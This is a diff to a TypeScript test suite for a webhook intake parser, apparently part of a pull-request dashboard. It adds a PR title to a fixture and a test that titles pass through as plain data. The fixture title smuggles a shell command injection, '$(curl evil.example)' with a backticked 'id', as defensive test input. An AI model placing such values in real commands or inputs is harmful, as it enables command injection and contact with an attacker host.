@@ -657,7 +657,18 @@ describe('webhook intake', () => {
       event: {
         deliveryId: 'd-1',
         action: 'opened',
-        pr: { number: 7, headSha: SHA_B, baseSha: SHA_A, baseRef: 'main', author: 'dev-ada', isFork: false, isDraft: false, labels: ['frontend'], seq: Date.parse('2026-11-30T09:00:00Z') },
+        pr: {
+          number: 7,
+          headSha: SHA_B,
+          baseSha: SHA_A,
+          baseRef: 'main',
+          author: 'dev-ada',
+          title: 'Round the primary button $(curl evil.example) `id`',
+          isFork: false,
+          isDraft: false,
+          labels: ['frontend'],
+          seq: Date.parse('2026-11-30T09:00:00Z'),
+        },
       },
     });
 
@@ -714,6 +725,17 @@ describe('webhook intake', () => {
     return parseWebhook('issue_comment', 'd-5', p);
   };
 
+  it('[DASH-011] a pull_request delivery carries the title as data, and a delivery without one carries none', () => {
+    const renamed = structuredClone(hookPullRequest);
+    renamed.action = 'edited';
+    renamed.pull_request.title = 'Rounder buttons';
+    const parsed = parseWebhook('pull_request', 'd-5', renamed);
+    expect(parsed).toMatchObject({ kind: 'pull_request', event: { action: 'edited', pr: { number: 7, title: 'Rounder buttons' } } });
+    const untitled = structuredClone(hookPullRequest) as unknown as { pull_request: Record<string, unknown> };
+    delete untitled.pull_request.title;
+    const none = parseWebhook('pull_request', 'd-6', untitled);
+    expect(none.kind === 'pull_request' && 'title' in none.event.pr).toBe(false);
+  });
   it('[AUTHZ-006] parses the approve command naming the SHA from a PR comment', () => {
     expect(parseWebhook('issue_comment', 'd-5', hookComment)).toEqual({
       kind: 'command',
